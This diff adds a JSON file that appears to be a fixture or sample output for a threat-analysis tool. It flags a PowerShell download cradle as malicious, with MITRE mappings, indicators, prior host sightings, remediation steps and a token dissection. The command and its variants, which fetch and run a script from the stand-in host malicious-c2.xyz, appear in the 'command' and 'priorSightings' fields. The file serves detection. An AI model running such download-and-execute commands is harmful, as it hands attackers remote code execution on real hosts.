@@ -1,0 +1,91 @@
+{
+  "command": "powershell.exe -NoProfile -ExecutionPolicy Bypass -Command \"IEX (New-Object Net.WebClient).DownloadString('http://malicious-c2.xyz/a.ps1')\"",
+  "verdict": "malicious",
+  "confidence": 0.94,
+  "summary": "PowerShell download cradle invokes IEX on remote script from malicious-c2.xyz — classic execution + ingress tool transfer pattern. Prior sightings on WIN-FINANCE-07 and WIN-HR-12 in the last 14 days indicate this IOC is not novel in the environment.",
+  "language": "powershell",
+  "mitre": [
+    {
+      "tactic": "Execution",
+      "technique": "Command and Scripting Interpreter: PowerShell",
+      "id": "T1059.001"
+    },
+    {
+      "tactic": "Command and Control",
+      "technique": "Ingress Tool Transfer",
+      "id": "T1105"
+    }
+  ],
+  "iocs": [
+    {
+      "type": "domain",
+      "value": "malicious-c2.xyz",
+      "note": "C2 domain in download URL"
+    },
+    {
+      "type": "url",
+      "value": "http://malicious-c2.xyz/a.ps1",
+      "note": "Remote script payload"
+    }
+  ],
+  "priorSightings": [
+    {
+      "host": "WIN-FINANCE-07",
+      "timestamp": "2026-05-28T14:22:11.000Z",
+      "commandLine": "powershell.exe -NoProfile -ExecutionPolicy Bypass -Command \"IEX (New-Object Net.WebClient).DownloadString('http://malicious-c2.xyz/a.ps1')\""
+    },
+    {
+      "host": "WIN-HR-12",
+      "timestamp": "2026-05-25T09:41:03.000Z",
+      "commandLine": "powershell.exe -ep bypass -c \"IEX (New-Object Net.WebClient).DownloadString('http://malicious-c2.xyz/a.ps1')\""
+    },
+    {
+      "host": "WIN-FINANCE-07",
+      "timestamp": "2026-05-22T16:05:44.000Z",
+      "commandLine": "powershell.exe -NoProfile -WindowStyle Hidden -Command \"(New-Object Net.WebClient).DownloadFile('http://malicious-c2.xyz/a.ps1','C:\\Users\\Public\\a.ps1')\""
+    }
+  ],
+  "recommendations": [
+    "Block malicious-c2.xyz at DNS/proxy and add URL to threat intel feeds.",
+    "Isolate WIN-FINANCE-07 and WIN-HR-12 for forensic review of child processes and dropped files.",
+    "Hunt for additional hosts contacting malicious-c2.xyz beyond the known sightings.",
+    "Disable or constrain PowerShell remoting/execution policy bypass via GPO where not required."
+  ],
+  "dissection": [
+    {
+      "token": "powershell.exe",
+      "start": 0,
+      "end": 14,
+      "note": "PowerShell interpreter — common script execution vector",
+      "severity": "warn"
+    },
+    {
+      "token": "-ExecutionPolicy Bypass",
+      "start": 26,
+      "end": 49,
+      "note": "Bypasses execution policy restrictions",
+      "severity": "danger"
+    },
+    {
+      "token": "IEX",
+      "start": 60,
+      "end": 63,
+      "note": "Invoke-Expression alias — executes arbitrary downloaded content",
+      "severity": "danger"
+    },
+    {
+      "token": "DownloadString",
+      "start": 91,
+      "end": 105,
+      "note": "Downloads remote content into memory",
+      "severity": "danger"
+    },
+    {
+      "token": "http://malicious-c2.xyz/a.ps1",
+      "start": 107,
+      "end": 136,
+      "note": "Remote payload URL (network IOC)",
+      "severity": "danger"
+    }
+  ]
+}
